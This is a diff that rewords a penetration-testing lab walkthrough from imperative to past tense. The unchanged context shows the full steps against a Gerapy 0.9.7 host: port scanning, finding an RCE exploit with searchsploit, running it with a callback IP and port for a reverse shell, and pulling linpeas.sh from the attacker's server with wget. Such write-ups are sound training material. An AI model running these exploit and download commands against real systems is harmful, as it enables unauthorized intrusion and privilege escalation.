@@ -2,7 +2,7 @@
 
 ## Initial access
 
-Run `autorecon` to enumerate open ports and services:
+Ran `autorecon` to enumerate open ports and services:
 
 ```
 sudo autorecon 192.168.112.24
@@ -23,7 +23,7 @@ Open ports discovered:
     ```
     - `http://192.168.112.24:8000/SilverStream`
 
-Run `nmap` with more detailed flags:
+Ran `nmap` with more detailed flags:
 
 ```
 nmap -sVC -p- -v -T4 -sT --open 192.168.112.24
@@ -46,7 +46,7 @@ Explore `http://192.168.112.24:8000` — redirects to `http://192.168.112.24:800
 
 Explore `http://192.168.112.24:8000/#/home` — the dashboard shows `Copyright © 2026 Gerapy v0.9.7 All Rights Reserved.`
 
-Check for vulnerabilities in Gerapy:
+Checked for vulnerabilities in Gerapy:
 
 ```
 searchsploit gerapy
@@ -79,7 +79,7 @@ The exploit requires an existing project to be present on the target.
 
 Create a new project at `http://192.168.112.24:8000/#/project` with the name `test`. The Upload and Clone fields can be left empty.
 
-Run the remote code execution script:
+Ran the remote code execution script:
 
 ```
 python3 50640.py -t 192.168.112.24 -p 8000 -L 192.168.45.189 -P 4443
@@ -128,7 +128,7 @@ app@ubuntu:~/gerapy$ cat /home/app/local.txt
 
 ## Privilege escalation
 
-Upload `linpeas.sh` to the target. On the attacking machine, start a Python HTTP server:
+Uploaded `linpeas.sh` to the target. On the attacking machine, start a Python HTTP server:
 
 ```
 # Host
@@ -145,7 +145,7 @@ app@ubuntu:~/gerapy$ which wget
 app@ubuntu:~/gerapy$ wget http://192.168.45.189:9001/linux/enum/linpeas.sh
 ```
 
-Run `linpeas.sh` to enumerate privilege escalation vectors:
+Ran `linpeas.sh` to enumerate privilege escalation vectors:
 
 ```
 app@ubuntu:/tmp$ chmod +x linpeas.sh
